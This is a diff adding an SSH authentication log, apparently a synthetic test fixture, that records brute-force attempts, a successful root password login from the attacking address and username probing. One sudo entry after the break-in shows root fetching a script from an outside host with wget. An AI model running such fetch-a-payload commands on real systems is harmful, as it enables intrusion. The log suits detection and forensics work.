@@ -1,0 +1,30 @@
+Aug  4 03:11:02 web01 sshd[8801]: Server listening on 0.0.0.0 port 22.
+Aug  4 03:12:41 web01 sshd[9012]: Invalid user admin from 203.0.113.44 port 51102
+Aug  4 03:12:41 web01 sshd[9012]: Failed password for invalid user admin from 203.0.113.44 port 51102 ssh2
+Aug  4 03:12:43 web01 sshd[9012]: Connection closed by invalid user admin 203.0.113.44 port 51102 [preauth]
+Aug  4 03:12:47 web01 sshd[9014]: Invalid user oracle from 203.0.113.44 port 51188
+Aug  4 03:12:47 web01 sshd[9014]: Failed password for invalid user oracle from 203.0.113.44 port 51188 ssh2
+Aug  4 03:12:52 web01 sshd[9016]: Failed password for root from 203.0.113.44 port 51230 ssh2
+Aug  4 03:12:55 web01 sshd[9016]: Failed password for root from 203.0.113.44 port 51230 ssh2
+Aug  4 03:12:58 web01 sshd[9016]: Failed password for root from 203.0.113.44 port 51230 ssh2
+Aug  4 03:12:58 web01 sshd[9016]: error: maximum authentication attempts exceeded for root from 203.0.113.44 port 51230 ssh2 [preauth]
+Aug  4 03:13:01 web01 CRON[9021]: pam_unix(cron:session): session opened for user root by (uid=0)
+Aug  4 03:13:20 web01 sshd[9040]: Invalid user testuser from 203.0.113.44 port 51402
+Aug  4 03:13:22 web01 sshd[9040]: Failed password for invalid user testuser from 203.0.113.44 port 51402 ssh2
+Aug  4 03:13:30 web01 sshd[9044]: Accepted password for root from 203.0.113.44 port 51466 ssh2
+Aug  4 03:13:30 web01 sshd[9044]: pam_unix(sshd:session): session opened for user root by (uid=0)
+Aug  4 03:13:35 web01 sudo:   root : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://198.18.0.9/x.sh
+Aug  4 03:14:22 web01 sshd[9101]: Accepted password for deploy from 192.0.2.15 port 60122 ssh2
+Aug  4 03:15:33 web01 sshd[9140]: Accepted publickey for ci-runner from 192.0.2.90 port 33210 ssh2: RSA SHA256:9kQmZ0V1oXbP2sNc7hLuTfR3aYdEwG6ijKlMnOpQrSt
+Aug  4 03:16:40 web01 systemd-logind[712]: New session 42 of user deploy.
+Aug  4 03:31:00 web01 sshd[9310]: Failed password for postgres from 198.51.100.7 port 40101 ssh2
+Aug  4 03:33:00 web01 sshd[9322]: Failed password for postgres from 198.51.100.7 port 40118 ssh2
+Aug  4 03:35:00 web01 sshd[9334]: Failed password for postgres from 198.51.100.7 port 40140 ssh2
+Aug  4 03:37:00 web01 sshd[9346]: Failed password for postgres from 198.51.100.7 port 40166 ssh2
+Aug  4 03:39:00 web01 sshd[9358]: Failed password for postgres from 198.51.100.7 port 40191 ssh2
+Aug  4 03:41:00 web01 sshd[9370]: Failed password for postgres from 198.51.100.7 port 40212 ssh2
+Aug  4 03:50:10 web01 sshd[9401]: Invalid user git from 192.0.2.200 port 44001
+Aug  4 03:52:40 web01 sshd[9412]: Invalid user jenkins from 192.0.2.200 port 44120
+Aug  4 03:55:05 web01 sshd[9423]: Invalid user ansible from 192.0.2.200 port 44255
+Aug  4 04:02:11 web01 sshd[9455]: Failed password for backup from 2001:db8::dead:beef port 47712 ssh2
+Aug  4 04:05:00 web01 sshd[9460]: Accepted publickey for deploy from 192.0.2.15 port 33990 ssh2: ED25519 SHA256:AbCdEfGhIjKlMnOpQrStUvWxYz0123456789aBcDeFg
